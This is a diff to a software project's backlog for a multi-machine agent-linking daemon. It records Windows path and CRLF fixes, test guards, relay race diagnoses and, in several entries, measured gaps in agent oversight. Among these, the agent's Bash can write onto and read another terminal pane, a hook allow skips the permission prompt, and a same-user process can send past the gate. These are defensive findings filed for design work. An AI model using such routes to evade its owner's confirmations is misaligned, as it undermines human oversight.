+  - Why deferred: ADDENDUM 8 allows no behaviour change in W-DAEMON's notes round (PC run 3 must stay at the READY head); for a FOLLOW-UP lane: add the eleven names (a stricter rule), read Microsoft's page that day, extend `win_rules`
+  - Discovered: QA-W-DAEMON 2026-11-22
+  - Closed: 2026-11-22 by lane WIN-FOLLOWUP (W-1): `WIN_RESERVED` holds the 33 names; Microsoft's naming page (https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file, read 2026-11-22) lists the six with a superscript; COM0, LPT0, CONIN$, CONOUT$, CLOCK$ are not on it (UNVERIFIED) and are refused all the same; `win_rules` tests and the red control `win_reserved_brief_list`. RAN ON PC at `97ccf0d` (Friday's WO-8, 2026-11-22): `coagentd` refused data folders named `COM0`, `CONIN$` and COM followed by U+00B9 (exit 1, nothing made); the refusal text does not echo the name, so it alone cannot tell `COM¹` from `COM1` (the PC seat showed by bytes that U+00B9 reached the command line unchanged); `win_rules` 16 passed. Further, RAN ON PC at `a074aca` (Friday's WO-10): `LPT0`, `CONOUT$`, `CLOCK$`, COM + U+00B2, COM + U+00B3, LPT + U+00B9, LPT + U+00B2, LPT + U+00B3, `com0` and `Com` + U+00B9 + `.txt` each refused through the program (exit 1, nothing made), with the same limit.
+- [x] Windows: three properties have no automatic guard (check N-3) — RESOLVED 2026-11-22 by lane WIN-FOLLOWUP (W-3)
+  - Where: crates/coagent-daemon/src/datadir.rs (the reparse-point refusal; `sync_all` in the Windows `write_atomic` and `quarantine_bytes`); engine.rs `run` (`cfg!(unix) &&` on the socket-path length test)
+  - Symptom: a mutant that drops any of them survives every automatic test: the reparse refusal is shown only by the ignored hand test (green on the PC at 07a9d13, never shown RED); no test can see `sync_all`; the PC's paths are short, so the length test's `cfg!(unix)` is never exercised (its failure direction is a refusal)
+  - Why deferred: no behaviour change in this round; for a FOLLOW-UP lane: source-text guards that run on the Mac (like `m19`), asserting the Windows `write_atomic` body holds `sync_all` and the length test holds `cfg!(unix) &&`; no `\n` in their patterns (CRLF checkouts, Q-B)
+  - Discovered: QA-W-DAEMON 2026-11-22
+  - Closed: 2026-11-22 by lane WIN-FOLLOWUP (W-3): crates/coagent-daemon/tests/win_guards.rs, three source-text guards that run on every system (the reparse-point refusal, `sync_all` in the Windows writes, `cfg!(unix) &&` on the length test), each with mutated copies that must fail inside the test; no line end in any pattern. Text guards: a later honest refactor of those lines must update them. RAN ON PC at `97ccf0d` (Friday's WO-8, 2026-11-22): `win_guards` 4 passed.
+- [x] Windows: a case-sensitive parent folder lets a different-case sibling of the profile through (check N-4) — RESOLVED 2026-11-22 by lane WIN-FOLLOWUP (W-2)
+  - Where: crates/coagent-daemon/src/datadir.rs `win_data_dir_rule` (W-2 step 5 folds ASCII case on the profile's names) and the walk in `open_windows` (it spells each level as the data folder does)
+  - Symptom: if the profile's PARENT is marked case-sensitive (`fsutil file setCaseSensitiveInfo`, general knowledge, UNVERIFIED) and holds `ANN` beside `ann`, then `--data-dir C:\Users\ANN\x` with `USERPROFILE=C:\Users\ann` passes the rule and the walk and opens the sibling (REASONED, NEVER RUN). Only an Administrator can set that flag above a real profile (`C:\Users` is not writable by a normal user); the NOT CHECKED list already names "folders above the profile". PC item P-2 of the check's section 12 would show it on a made-up folder
+  - Why deferred: the brief mandated the ASCII fold; no behaviour change in this round; for a FOLLOW-UP lane: compare the profile part byte-exact after `/` -> `\` (refuse a case difference in the profile's own names; a Minor refusal at most)
+  - Discovered: QA-W-DAEMON 2026-11-22
+  - Closed: 2026-11-22 by lane WIN-FOLLOWUP (W-2): each profile name is compared byte for byte; a name that differs only in ASCII case is refused as `ProfileSpelledDifferently` ("the data folder spells the user profile folder (USERPROFILE) in another letter case: spell that part exactly as USERPROFILE does"), any other difference stays `OutsideProfile`; the drive letter keeps its ASCII fold (REASONED: a drive letter is not a folder). A user-visible tightening on Windows. Red controls `win_profile_ascii_fold` (new) and `win_profile_case_exact` (now the drive only). RAN ON PC at `97ccf0d` (Friday's WO-8, 2026-11-22): `--data-dir <made-up>\PROF\d` with `USERPROFILE=<made-up>\prof` exited 1 with "data directory refused: the data folder spells the user profile folder (USERPROFILE) in another letter case: spell that part exactly as USERPROFILE does", nothing made; `win_guest`'s OutsideProfile text test and `win_datadir` passed unchanged. The case-sensitive parent itself: NEVER RUN on a real case-sensitive folder (on the PC, marking one was refused without elevation, "Access is denied", Friday's WO-10); shown by the rule's tests on every system. `--data-dir "%USERPROFILE%\<folder>"` as a child Command Prompt expanding its own made-up USERPROFILE: RAN ON PC at `a074aca` (WO-10), started and idled out, exit 0.
+- [ ] Windows: a second Ctrl-C during `shutdown` ends the daemon the default way (check N-5)
+  - Where: crates/coagent-daemon/src/engine.rs `StopSignals::recv` (the one `ctrl_c()` future is done and dropped after the first Ctrl-C)
+  - Symptom: with no listener left, tokio's handler returns 0 (READ `tokio-1.54.1/src/signal/windows/sys.rs` `handler`) and Windows ends the process mid-shutdown, with no "stopped" line; on Unix the two watchers live until `run` returns. READ, NEVER RUN. It lands on the crash path the recovery rules cover (docs/DAEMON.md rows 45, 46)
+  - Why deferred: a note only (ADDENDUM 8); a fix (keep a listener alive until `run` returns) is a behaviour change for a FOLLOW-UP lane
+  - Discovered: QA-W-DAEMON 2026-11-22
+- [ ] Windows: `--gate` refused by the program only; Windows `read` checks then follows (check N-7)
+  - Where: crates/coagent-daemon/src/main.rs (`--gate` arm, W-8) vs. the library's `DaemonConfig::gate`; datadir.rs Windows `read` (`symlink_metadata`, then `fs::read`)
+  - Symptom: a Rust caller of the library on Windows can still set `DaemonConfig::gate` (not reachable through `coagentd`); a link put in place by a same-user program between the `symlink_metadata` check and the `fs::read` is followed (inside the NOT CHECKED "anything that changes after the start")
+  - Why deferred: W-8 as ruled ("nothing else in the gate changes"); a note for a FOLLOW-UP lane (refuse `gate` in `run` on Windows; open-then-check on Windows)
+  - Discovered: QA-W-DAEMON 2026-11-22
+  - 2026-11-24 DAEMON-NOTES at abc4536: the first half is done: `run` refuses `DaemonConfig::gate` on Windows through the same pure rule as `--gate` (`engine::gate_refusal`; tests `tests/dn_help.rs`); the Windows `read` half is WIN-SECURITY's and stays open
+- [ ] Windows: the policy crate's reserved-name list lacks `CLOCK$` (the sibling of WIN-FOLLOWUP W-1)
+  - Where: crates/coagent-policy/src/path/winrules.rs:19-23 (`RESERVED`: holds COM0, LPT0, the superscripts, CONIN$, CONOUT$; not CLOCK$)
+  - Symptom: the daemon's data-folder rule (crates/coagent-daemon/src/datadir.rs `WIN_RESERVED`) refuses `CLOCK$` since WIN-FOLLOWUP; the policy crate's Windows path rules do not, so the two lists differ by that one name. Microsoft's naming page (read 2026-11-22) does not list CLOCK$ either (UNVERIFIED whether Windows reserves it)
+  - Why deferred: the policy crate is not this lane's (its brief names it as a known sibling, not in scope); for that crate's owner
+  - Discovered: WIN-FOLLOWUP 2026-11-22
+- [x] `coagentd --help` shows the `ctl` request in single quotes, which the Windows Command Prompt does not take
+  - Where: crates/coagent-daemon/src/main.rs:27 (`coagentd ctl --data-dir <dir> '<json request line>'`) and :7 (the header comment)
+  - Symptom: on Windows the Command Prompt form is the JSON in double quotes with each inner `"` written `\"` (RAN ON PC at `3337192`, Friday's WO-7 part 1; preview/demo/windows.md step 4); the usage text shows only the Unix shell's single-quoted form
+  - Why deferred: product help text in main.rs, which WIN-FOLLOWUP may not edit (its brief names it out of scope)
+  - Discovered: WIN-FOLLOWUP 2026-11-22
+  - Resolved: DAEMON-NOTES at abc4536 (the "On Windows:" block shows the Command Prompt form; test `tests/dn_help.rs`)
+- [x] coagent-relay: `candidates::a_closed_first_candidate_falls_through_to_the_live_second_and_says_why` on Windows — RESOLVED 2026-11-22 by lane WIN-FOLLOWUP (W-5)
+  - Where: crates/coagent-relay/tests/candidates.rs (the test's own 5 s budget, WIN-FOLLOWUP W-5)
+  - Symptom: on the owner's PC (Friday's WO-3, commit `1f58dce`) a refused connect to a closed loopback port took 2,039-2,052 ms, past the file's 500 ms budget, so the test reported a timeout; WIN-FOLLOWUP gave this one test a 5 s budget, every assertion unchanged
+  - Why deferred: open until a PC run showed the 5 s budget holds
+  - Discovered: WIN-FOLLOWUP 2026-11-22
+  - Closed: 2026-11-22 by lane WIN-FOLLOWUP (W-5), in the same edit: RAN ON PC at `97ccf0d` (Friday's WO-8, 2026-11-22): the test passed (the `candidates` program: 4 passed in 2.06 s).
+- [x] Two stale Windows sentences in places WIN-FOLLOWUP may not edit — RESOLVED 2026-11-23 by lane WIN-FOLLOWUP (notes round, ADDENDUM 4 item 5)
+  - Where: crates/coagent-daemon/src/datadir.rs, the doc comment of `WinPathFault` (about :483-485, "The lists behind `ForbiddenCharacter` and `ReservedName` … are UNVERIFIED against Microsoft's own pages"); docs/DAEMON.md 6a, "**Tests.**" paragraph (names win_rules, win_datadir, win_guest, not the new win_guards)
+  - Symptom: both say LESS than is now true: 28 of the 33 reserved names are on Microsoft's naming page (read 2026-11-22; `WIN_RESERVED`'s own doc comment says so), and `tests/win_guards.rs` (W-3) also runs on every system (docs/WINDOWS-TESTS.md names it)
+  - Why deferred: outside the places the WIN-FOLLOWUP brief lets that lane edit (in datadir.rs only named items; in docs/DAEMON.md 6a only the steps 3 and 5 and text naming the reserved list or the case rule)
+  - Discovered: WIN-FOLLOWUP 2026-11-22
+  - Closed: 2026-11-23 by lane WIN-FOLLOWUP (notes round; Friday's ADDENDUM 4 item 5 allowed it, words only): `WinPathFault`'s doc comment now says the forbidden characters are UNVERIFIED and points to `WIN_RESERVED` for the reserved names (28 of 33 on Microsoft's page); docs/DAEMON.md 6a "Tests." names `tests/win_guards.rs`. Comment lines only in datadir.rs (no code line changed). Nothing to run on the PC.
+- [ ] `.gitattributes` (`* text=auto eol=lf`) would rewrite a future CRLF fixture, `.bat`/`.cmd` file or mostly-text binary (check N-3)
+  - Where: .gitattributes (root, WIN-FOLLOWUP W-4)
+  - Symptom: the independent check (QA-WIN-FOLLOWUP, 2026-11-23) TESTED in a scratch tree that a fixture that must hold CRLF, a `.bat` file and a mostly-printable binary with CRLF and no NUL in its first 8,000 bytes are each rewritten to LF on add, and that a `.bat`/`.cmd` checks out with LF on Windows; the PC seat wrote its own `.cmd` helpers with CRLF "so cmd's goto/labels work" (WO-7 part 1). Whether `cmd.exe` mis-runs an LF-only `.bat`/`.cmd` is UNVERIFIED. 0 such files exist today
+  - Why deferred: nothing to protect yet (Friday's ADDENDUM 4 item 6: BACKLOG only, no attribute line now). Suggested scope, when the first such file is added: explicit lines (`*.bat text eol=crlf`, `*.cmd text eol=crlf`, `*.<binary ext> binary`), or a check in scripts/check.sh that `git ls-files --eol` shows no `w/crlf` on a `text=auto` entry
+  - Discovered: QA-WIN-FOLLOWUP 2026-11-23
+- [ ] Windows: four shapes the text guards of tests/win_guards.rs do not see (check N-1)
+  - Where: crates/coagent-daemon/tests/win_guards.rs (guards 1 and 3) over src/datadir.rs and src/engine.rs
+  - Symptom: product mutants that remove a guarded property and still pass the text guards (the check's section 4): a local `macro_rules! cfg` making `cfg!(unix)` true (guard 3; the Windows clippy `-D warnings` does not catch it either); a decoy second `#[cfg(windows)] fn win_check_dir` in another module (guard 1; Windows clippy catches it); a local `const WIN_FILE_ATTRIBUTE_REPARSE_POINT: u32 = 0;` shadowing the real one (guard 1; Windows clippy catches it); an early return before `win_check_dir`'s first `if` (guard 1; Windows clippy catches it). Text guards cannot see control flow or name resolution; the file's doc comment says so, one sentence each
+  - Why deferred: Friday's ADDENDUM 4 item 3 ruled these are NOT chased in the notes round (the guards were tightened only for the multi-line comment, `#[cfg(any())]`, `if false` and the wrapped second length test). A real fix is a Windows run of the behaviour (the junction test un-ignored on a machine that can make one, a length test on Windows) or a guard that parses Rust
+  - Discovered: QA-WIN-FOLLOWUP 2026-11-23
+- [ ] An old Windows checkout silently keeps CRLF after the `.gitattributes` commit
+  - Where: any working tree made with `core.autocrlf=true` before .gitattributes (`* text=auto eol=lf`, WIN-FOLLOWUP W-4) existed; docs/WINDOWS-TESTS.md section 1
+  - Symptom: RAN ON PC at `a074aca` (Friday's WO-10): a clone of `3337192` made with the default settings, then `git checkout` of `a074aca`: 724 of 801 working files stayed CRLF (`w/crlf attr/text=auto eol=lf`) and `git status --porcelain` was EMPTY, so git does not flag them; git rewrites a file on checkout only when its content changed. The source-text tests would then fail in that tree (REASONED). A fresh clone checks out LF (RAN ON PC three times, WO-8 to WO-10)
+  - Why deferred: docs give the remedy that ran (clone again); a detector is a new feature: a `coagent doctor` line or a check script could report any `w/crlf` entry from `git ls-files --eol` (in-place renormalising, `git add --renormalize .`, is NEVER RUN)
+  - Discovered: WIN-FOLLOWUP 2026-11-23 (PC run 3, the check's P-4)
+- [ ] A hand `send` passes the gate: on a gated host any same-user process that reaches the socket can send as this device with no ask (C2-REHEARSAL F3)
+  - Where: crates/coagent-daemon/src/engine.rs:1177-1181 (`Command::Send` goes straight to `cmd_send`, :1664, with no witness; reads take one first, :1182-1185); docs/DAEMON.md §8 "Known limit: a hand `send` is not gated"
+  - Symptom: RAN on Mac loopback 2026-11-23 (rehearsal seat C2-REHEARSAL): on a `--gate` host, `coagentd ctl … send` of a `request` and of a `reply` with `re` were both accepted (`ok:true`, `sent_now:true`) and both reached the peer, with no prompt, while `ctl inbox_read` and `ctl wait` on the same host were refused with `gate_missing`. The gate's ask on the agent's `send` tool call (it shows the exact outgoing content: docs/POLICY.md:245) covers the Claude Code tool call only; the owner's approval guards the agent's words, not those of another program running as the same user
+  - Why deferred: a design question, not decided here (lane SESSION-FINDINGS is words only). For a design round: should `send` need a witness as reads do (a PreToolUse for `mcp__plugin_coagent_link__send` decided allow/ask, consumed by the send)? Or should agent traffic and control traffic use separate sockets (a control socket for `ctl`)? Or is a same-user sender out of scope, as for other same-user limits in this file? Its interaction with the witness limit above ("bound by tool name and time, not to the MCP call") is part of the question
+  - Discovered: 2026-11-23 during C2-REHEARSAL (F3); filed by SESSION-FINDINGS
+- [ ] Unread peer text sits in clear in `<data>/inbox.json` (0600) until released: the gate guards the release over IPC, not the file (C2-REHEARSAL F4)
+  - Where: docs/DAEMON.md §2 (`inbox.json 0600 unread peer messages`) and §8 "Unread peer text at rest"; crates/coagent-daemon/src/store.rs (the only writer)
+  - Symptom: RAN on Mac loopback 2026-11-23 (C2-REHEARSAL): after the run, the gated host's `inbox.json` held the markers of two messages that were never released to any session; "only the gated session can read peer text" holds for IPC (`ctl inbox_read` → `gate_missing`), not for a same-user process reading the file
+  - Why deferred: is that acceptable under the gate's claim: the owner's call (no change proposed here)
+  - Discovered: 2026-11-23 during C2-REHEARSAL (F4); filed by SESSION-FINDINGS
+- [x] An empty `--relay-url ""` / `--relay-pin ""` is accepted at start and fails only at `invite`, with an empty reason (C2-REHEARSAL F7)
+  - Where: crates/coagent-daemon/src/main.rs:165-180 (`(Some(url), Some(pin))` taken as given: an empty url, and a pin that is empty after the `sha256:`/colon stripping, become `external_relay`); docs/DAEMON.md §7
+  - Symptom: RAN on Mac loopback 2026-11-23 (C2-REHEARSAL): a gated host started with both flags empty (as a sheet line gives when it reads a relay log that has no `url:` line yet) started normally, `status` ok; `invite` then answered `relay_unavailable` and the log said `coagentd: mailbox open failed: ` with nothing after the colon
+  - Why deferred: a code change (lane SESSION-FINDINGS is words only). Scope: refuse at start, exit 2, when either value is empty after trimming (and the pin after stripping), with a fixed text naming the flag; a test beside the existing "go together" refusal; separately, the empty reason in the `mailbox open failed` line
+  - Discovered: 2026-11-23 during C2-REHEARSAL (F7); filed by SESSION-FINDINGS
+  - Resolved: DAEMON-NOTES at abc4536 (exit 2 before any start with `coagentd: --relay-url is empty` / `coagentd: --relay-pin is empty after removing "sha256:" and colons`; a connect with no candidate says `no usable relay candidate`; tests `tests/dn_flags.rs`, `link::tests::connect_with_no_candidate_names_why`)
+- [ ] A lost invitation blocks a new one until `end` (or its 600 s timeout): should it be replaceable without `end`?
+  - Where: crates/coagent-daemon/src/engine.rs:1458-1464 (`invite` refuses while `session_active()`, :1417-1424, which counts a waiting pairing); `cmd_end`, :2016-2037; docs/DAEMON.md §4 "One invitation at a time"
+  - Symptom: RAN on the owner's two machines 2026-11-23 (the first link: an invitation written to a missing removable drive was lost, and the next `invite` answered `session_active` until `end`) and on Mac loopback 2026-11-23 (C2-REHEARSAL F5, F6: a second `invite` while one waits → `session_active`; `end` → `ended:true` with an ended session on record, and the pairing `failed`, "ended by the local user"; then `invite` worked)
+  - Why deferred: a behaviour question for the owner / a design round, not decided here: should a new `invite` replace a waiting one (burning the old mailbox), should `invite` take an explicit replace flag, or is `end` first the right rule? Documented in docs/DAEMON.md §4 meanwhile
+  - Discovered: 2026-11-23 during the first cross-machine link and C2-REHEARSAL; filed by SESSION-FINDINGS
+- [ ] `preview/make-plugin.sh` and `preview/lib/pvpaths.py` do not know Windows (`.exe`, named pipes, an MCP-only plugin)
+  - Where: preview/lib/pvpaths.py:122-125 (looks for `coagent-hook` and `coagent-mcp` without `.exe`, so `render` refuses a Windows bin folder: REASONED, never run on Windows), :24 and :126-128 (the macOS 103-byte socket rule, meaningless for a pipe), :139-145 (always writes `hooks/`); preview/make-plugin.sh:20 (bash, `python3 -I`)
+  - Symptom: on the owner's PC the MCP-only plugin was written by hand instead (two files, no `hooks` folder; RAN ON PC at `3164374`, WO-11 and WO-12; preview/demo/windows.md section 7)
+  - Why deferred: `preview/*.sh` and `preview/lib/**` are outside lane SESSION-FINDINGS (words only). Scope: `.exe` names on Windows, no socket-length rule for a pipe, an MCP-only option (no `hooks/`, as `lan.md` tier 2 and the Windows guest need), JSON-escaped Windows paths, and a way to run it without bash (or a documented hand layout only)
+  - Discovered: 2026-11-23 (the C2 plan draft, section 1); filed by SESSION-FINDINGS
+- [x] `preview/demo/setup.sh`'s printed headings skip "## 2." (C2-REHEARSAL F11)
+  - Where: preview/demo/setup.sh:45 ("## 1. Settings checksums before") then :48 ("## 3. Daemons …")
+  - Symptom: RAN on Mac loopback 2026-11-23 (C2-REHEARSAL section 2): COMMANDS.txt numbers 1, 3, 4, … 11; a sheet that cites "setup.sh step 2" has nothing to point at
+  - Why deferred: `setup.sh` is not edited by lane SESSION-FINDINGS. Scope: renumber the headings (and any doc that cites them by number)
+  - Discovered: 2026-11-23 during C2-REHEARSAL (F11); filed by SESSION-FINDINGS
+  - Resolved: WORDS-AND-TOOLING at 4039f96: the printed headings are now 1 to 10 consecutive (printed text only); no committed document cites a setup.sh heading by number (git grep), so none changed with it
+- [ ] `preview/demo/setup.sh` writes `COMMANDS.txt` with mode 644 while every other file it makes is 600 (C2-REHEARSAL F11)
+  - Where: preview/demo/setup.sh:91 (`} | tee "$ROOT/COMMANDS.txt"`, created under the caller's umask)
+  - Symptom: RAN on Mac loopback 2026-11-23 (C2-REHEARSAL section 2): `-rw-r--r-- COMMANDS.txt` beside 0600 plugin files in a 0700 root. It holds paths and commands, no secret (READ)
+  - Why deferred: `setup.sh` is not edited by lane SESSION-FINDINGS. Scope: create it 0600 (a `umask 077` for the block, or `install -m 600`), for consistency
+  - Discovered: 2026-11-23 during C2-REHEARSAL (F11); filed by SESSION-FINDINGS
+- [ ] A sheet's `mkdir <root>` before `preview/demo/setup.sh <root>` collides with setup.sh's refusal of a root that exists (C2-REHEARSAL F12)
+  - Where: preview/demo/setup.sh:26 (refuses an existing root, exit 3) and :30 (makes the root itself, mode 700); the first link's relay block (outside the repository) began with `mkdir -m 700 $R`
+  - Symptom: REASONED (C2-REHEARSAL F12, not run): run in either order, one of the two fails (setup.sh refuses the root the `mkdir` made, or the `mkdir` prints an error on the root setup.sh made); joined with `;`, the error prints and the rest still runs
+  - Why deferred: `setup.sh` is not edited by lane SESSION-FINDINGS; the sheets are not in the repository. Scope: say in `setup.sh`'s header and in `lan.md` that setup.sh makes the root and must run first (no `mkdir`), or let setup.sh accept an EMPTY existing root it owns with mode 700
+  - Discovered: 2026-11-23 during C2-REHEARSAL (F12); filed by SESSION-FINDINGS
+  - Partly resolved: WORDS-AND-TOOLING at 4039f96 (words half): setup.sh's header comment and lan.md step 2 now say setup.sh makes the root and it must not be `mkdir`ed first. The other option (accept an EMPTY existing root it owns) is code and stays open for the setup.sh code lane
+- [ ] A guest's first `chan.open` right after joining was refused once (`not_found`) on the first link, then reconnected; not seen in the second session: race or defect? (question for a diagnosis round)
+  - Where: crates/coagent-daemon/src/link.rs:288-291 (a `chan.open` answered with an error is "relay refused chan.open (<code>)", except `NotFound` when `create` is set) and :152-153 (`create` is the convener's only, so a joiner never re-creates); crates/coagent-relay/src/state.rs:608-611 (`chan_open` answers `NotFound` "no such channel" while the channel is not created); crates/coagent-daemon/src/engine.rs:2473-2479 (the log text "session link down ({why}); reconnecting"); crates/coagent-daemon/src/recovery.rs:1174 (the `reconnects` counter) (all READ)
+  - Symptom: first link, RAN on the owner's two machines 2026-11-23 (`3337192` builds; WO-7 part 2): the guest's log, right after "joined session …", said `session link down (relay refused chan.open (not_found)); reconnecting`, then "attached to the session channel (slot 1)", and its status showed `reconnects 1`. Second session the same day, RAN on the owner's two machines (`3164374` builds; WO-14): the guest's log has no such line (printed whole in the PC's report) and its status showed `reconnects 0` (its "connected" mail and every status it printed)
+  - Why deferred: a question, not a judgement: is the joiner's first `chan.open` racing the convener's `chan.create` (docs/DAEMON.md §4 steps 3-5: the convener sends the welcome, then both attach, the convener with `chan.create`). The relay logs give an order by connection number (READ, the coordinator's copies of the Mac relay's log of each session): first link, lines 38-45: after the pairing mailbox ended, a connection from the PC opened and was closed (`peer_closed`, "after 0 frames") BEFORE the Mac's next connection created the channel and attached slot 0, and then a further connection from the PC attached slot 1; second session, lines 26-31: the Mac's connection created the channel and attached slot 0 FIRST, then the PC's connection attached slot 1. The relay's timestamps are whole seconds (every one of those lines falls in one or two seconds), so this reading is NOT conclusive, and the question stays open, and is one refused open then expected, or a defect (a wait or a quieter log for a joiner's first `not_found`)? Not answered here (lane SESSION-FINDINGS, words only)
+  - Discovered: 2026-11-23 during the first cross-machine link (WO-7 part 2 notes); filed by SESSION-FINDINGS (ADDENDUM 1 item 13)
+  - 2026-11-24 DAEMON-NOTES at abc4536 (FR-5, diagnosis only): reproduced on loopback (`tests/dn_g28.rs`): a joiner's `chan.open` that reaches the relay before the convener's `chan.create` gives exactly one `not_found` and `reconnects 1`, healed by the next attempt after the 1 s backoff; the order is a race of the documented flow (the welcome is sent before the convener attaches). No change made; whether to wait or log it more quietly is for a ruling
+  - 2026-11-25 DAEMON-NEXT (the DAEMON-NOTES check's N5, record only): "healed within the backoff" holds for a convener whose `chan.create` comes within about 1 s; a slower one gives one refused open and one counted reconnect per backoff step (the check's measurement: 2.5 s hold → 2/2, 5 s → 3/3) and still heals. The entry stays open (FR-5 (b) unruled)
+- [x] The "sign in to Claude Code before the session step" sentence is owed in two more places (SESSION-FINDINGS STOP Q5)
+  - Where: preview/demo/one-mac.md, "Steps" table, step 6 (the host and guest `claude --model "$MODEL" --plugin-dir …` sessions); preview/demo/setup.sh, the text it prints under "## 5. Sessions" (into COMMANDS.txt)
+  - Symptom: RAN on the owner's two machines 2026-11-23 (the owner's report, second session): the host's interactive Claude Code session did not start working until the owner signed in to Claude Code in that terminal. preview/demo/lan.md, second-Mac side step 6, now says to check the sign-in first; the two texts above, which are where the host's session is actually started, do not
+  - Why deferred: neither file is lane SESSION-FINDINGS's (its owned files are docs/DAEMON.md, BACKLOG.md, lan.md, windows.md). Scope: one sentence in each, words only (setup.sh's printed text is in a heredoc, so its change is a script edit for that file's owner)
+  - Discovered: 2026-11-23 during the second cross-machine session; filed by SESSION-FINDINGS (ADDENDUM 2 item 8a)
+  - Resolved: WORDS-AND-TOOLING at 4039f96: one sentence in preview/demo/one-mac.md step 6 and in the text setup.sh prints under "## 4. Sessions" (the heading was "## 5." before the renumbering)
+- [ ] Older Windows text in docs/DAEMON.md predates the first cross-machine link and does not point to what has since run (the independent check's Note 3)
+  - Where: docs/DAEMON.md §6a "Windows": the opening paragraph ("Everything else is NEVER RUN"); the paragraph after "Refused on Windows, with these texts." on "Starting a session from Windows THROUGH a relay hosted elsewhere … the two flags themselves were not run on Windows"; and "What a run on a Windows machine must still show:", the bullet "a join through a relay hosted elsewhere: DONE, run 1 (`win_guest`; the relay was a `coagent relay` process on loopback of the same machine, not another machine)"
+  - Symptom: each is true as the record of its run, but a reader gets no pointer to preview/demo/windows.md sections 2, 5 and 7, where a Windows guest joining a relay on ANOTHER machine, the tier 1 steps, and an agent on the PC against a paired daemon RAN on the owner's two machines on 2026-11-23 (`3337192` builds in the first link, `3164374` in the second)
+  - Why deferred: §6a is outside lane SESSION-FINDINGS's closed list (its DAEMON.md items are §4, §7 and §8). Scope: a later docs pass re-tags those lines against the session records (WO-7 part 2, WO-14) and points to windows.md §2, §5, §7
+  - Discovered: 2026-11-23 by the independent check of SESSION-FINDINGS (Note 3); filed by SESSION-FINDINGS (ADDENDUM 2 item 8b)
+- [ ] A command run by the agent's Bash can open another same-user pty (a tmux pane made by the runner) by its device path, write onto it and read a line typed there (U-B1 M7)
+  - Where: design note 21 P2 / R6 (the switch to ALLOW "on a surface the agent cannot drive"); spikes/U-B1-hook-allow-silent/RESULT.md rows M7, M7+ (raw/M7-agentpane/)
+  - Symptom: MEASURED on the Mac 2026-11-23, Claude Code 2.1.330: `/dev/tty` fails in the agent's Bash ("Device not configured"), but a command the agent ran opened `/dev/ttys010` (another pane, mode `crw--w----`) by path, wrote `WRITTEN-BY-AGENT-COMMAND` onto its screen, and read a line typed there (`TTYLINE99`)
+  - Why deferred: lane ALLOW-MEASURE measures only. Limits of the measurement: the opening command ran because the hook answered allow; Claude Code's sandbox was off (see addendum 1 M10 for sandbox on); the device path was given in the prompt. Addendum 1 M10 (MEASURED): with Claude Code's sandbox ON (`--settings` `sandbox.enabled`), the same open was refused ("Operation not permitted", write and read). Other routes (tmux send-keys, AppleScript, TIOCSTI) were not tried. For the design round (P2 surface): a typed terminal confirmation must not be counted as agent-proof
+  - Discovered: 2026-11-23 during ALLOW-MEASURE (U-B1 M7)
+- [ ] Result capture must register `PostToolUseFailure` as well as `PostToolUse`; a failed Bash call never reaches `PostToolUse` (U-B1 M6)
+  - Where: docs/DAEMON.md:868 (the hook is registered for PreToolUse and ConfigChange only); design note 21 R10 (result column); spikes/U-B1-hook-allow-silent/raw/M6-hl/hook.stdin.jsonl
+  - Symptom: MEASURED 2026-11-23, Claude Code 2.1.330: `exit 3` arrived as `PostToolUseFailure` with `error: "Exit code 3\nM6-OUT\nM6-ERR"` (exit code only as text, stdout and stderr merged); Write's `PostToolUse` carries the whole content but no size field
+  - Why deferred: no product change in lane ALLOW-MEASURE. What a result lane must handle: failed Bash calls arrive only as `PostToolUseFailure`; the exit code exists only inside the `error` text; stdout and stderr are merged there. The choice of how is for the design round (result lane)
+  - Discovered: 2026-11-23 during ALLOW-MEASURE (U-B1 M6)
+- [ ] An owner-only line via hook `systemMessage` is stored in Claude Code's transcript on disk and sent to stream-json/SDK hosts (U-B1 M3)
+  - Where: design note 21 R11 ("never enters the agent's context"); spikes/U-B1-hook-allow-silent/RESULT.md row M3 (raw/M3-*/transcript_marker_counts.txt, raw/M3-hl/stream.jsonl)
+  - Symptom: MEASURED 2026-11-23, Claude Code 2.1.330: the `systemMessage` marker showed in the pane and was in no `api-request-blob` record, but it is in the transcript's `hook_success` and `hook_system_message` records and in the stream as a `system/informational` event. Whether those records are replayed to the model later (resume, compaction) is UNVERIFIED
+  - Why deferred: measurement lane. Scope: if the gate ever uses `systemMessage`, put in it only what may sit in the agent's transcript; LOCAL ACTIVITY stays in CoAgent's own viewer
+  - Discovered: 2026-11-23 during ALLOW-MEASURE (U-B1 M3)
+- [ ] Claude Code's own pane does not keep a Bash command's text on screen: it collapses to "Ran 1 shell command" in under 1.55 s (U-B1 M2)
+  - Where: design note 21 §3 step 3 ("met first by Claude Code's own transcript"); spikes/U-B1-hook-allow-silent/raw/M1-default-hook/frames.txt
+  - Symptom: MEASURED 2026-11-23, Claude Code 2.1.330: `⎿ $ echo M1-BASH-RAN > B1.txt` was visible under 0.95 s (default mode, 2 frames) and under 1.55 s (auto mode, 4 frames), bound = last frame without the text to the first frame without it; then only "Ran 1 shell command" remained; Write lines stay
+  - Why deferred: measurement lane. Scope: LOCAL ACTIVITY shows the whole command text (R10) rather than relying on Claude Code's pane
+  - Discovered: 2026-11-23 during ALLOW-MEASURE (U-B1 M2)
+- [ ] Fresh interactive sessions start in auto mode, and the auto-mode classifier model cannot be pinned to the smallest model; whether a hook allow outranks the server-side reviewer is not measured (U-B1 M1, M9)
+  - Where: spikes/U-B1-hook-allow-silent/RESULT.md (M1 fresh rows, "Claude Code facts met on the way", UNVERIFIED list)
+  - Symptom: MEASURED 2026-11-23, Claude Code 2.1.330: footer "auto mode on" with no flag; the debug log says `CLAUDE_CODE_AUTO_MODE_MODEL=claude-haiku-5-5` is ignored for a server-configured `claude-sonnet-5[1m]`. The two calls tried made no LOCAL classifier request (Claude Code skipped its local classifier), so they say nothing about the server-side reviewer; see M9 and its limit
+  - Why deferred: its no-hook control would send a classifier request to a model that is not the smallest; needs the coordinator's ruling on the model rule before it is run. Addendum 1 M9 (ruled by Friday; `python3 -c …` writing one file in cwd): with the hook allow, "Hook approved tool use for Bash, bypassing permission prompt" in 4 ms and no dialog (MEASURED); 0 local classifier requests; `/status` "Auto mode server: Enabled". M9 shows our allow decides Claude Code's local permission step in the auto mode; whether it outranks the server-side reviewer is unmeasured, for a reviewer that approves as for one that would refuse.
+  - Discovered: 2026-11-23 during ALLOW-MEASURE (U-B1 M1)
+- [x] `spikes/lib/rustenv.sh` sourced from a worktree points at the worktree's parent, which has no toolchain
+  - Where: spikes/lib/rustenv.sh:2 (`_COAGENT_ROOT` = three levels above `spikes/lib`)
